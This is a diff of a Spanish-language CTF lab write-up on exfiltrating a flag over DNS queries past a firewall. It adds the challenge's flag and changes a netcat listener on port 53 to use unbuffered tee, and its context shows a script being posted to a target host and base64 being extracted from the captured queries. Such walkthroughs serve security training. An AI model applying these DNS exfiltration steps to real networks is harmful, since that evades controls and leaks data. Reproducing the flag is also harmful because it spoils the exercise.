@@ -196,6 +196,8 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 
 ## 5. Flag.com (exfiltración por DNS)
 
+**Flag: `seclab{L34kINg D4TA iN DNS Qu3rIes, Cl3aveR}`**
+
 > El admin bloqueó todo puerto TCP y UDP (inbound y outbound) salvo el saliente de DNS, y además
 > puso un analizador de tráfico en capa L4: si mandás algo que no sea estrictamente una query DNS
 > (`dig`/`nslookup` con el flag en base64 en el nombre), el firewall lo bloquea igual aunque vaya
@@ -216,8 +218,13 @@ salida cruda de `nc` a un archivo con `tee` y extraemos el base64 de ahí con `s
 📍 **Terminal 1 — listener, grabando a archivo**:
 
 ```bash
-sudo nc -lvnup 53 | tee /tmp/dns_raw.bin
+sudo nc -lvnup 53 | stdbuf -o0 tee /tmp/dns_raw.bin
 ```
+
+> `stdbuf -o0` es importante: sin eso, `tee` bufferiza su escritura al archivo (no es una terminal)
+> y si cortás `nc` con `Ctrl+C` antes de que ese buffer se vuelque, el archivo queda incompleto o
+> vacío aunque la query sí haya llegado (confirmado en vivo: la query se veía en pantalla pero
+> `/tmp/dns_raw.bin` no tenía nada útil para extraer). Con `-o0` cada byte se escribe al toque.
 
 📍 **Terminal 2 — antes de nada, prueba local** (como pide el tip de la consigna; apuntá el `dig`
 a `127.0.0.1` para probar contra tu propio listener de arriba):
@@ -235,8 +242,8 @@ strings /tmp/dns_raw.bin | grep -oE '[A-Za-z0-9+/=]+exfil(test|com)' | sed -E 's
 echo
 ```
 
-Si imprime `TEST-FLAG-12345`, el mecanismo anda. Reiniciá el listener (`sudo nc -lvnup 53 | tee
-/tmp/dns_raw.bin` de nuevo, capa encima o borrá `/tmp/dns_raw.bin` antes si querés no mezclar con
+Si imprime `TEST-FLAG-12345`, el mecanismo anda. Reiniciá el listener (`sudo nc -lvnup 53 |
+stdbuf -o0 tee /tmp/dns_raw.bin` de nuevo, borrá `/tmp/dns_raw.bin` antes si querés no mezclar con
 la prueba anterior) y pasá al real:
 
 📍 **Terminal 2 — real, contra la VM**:
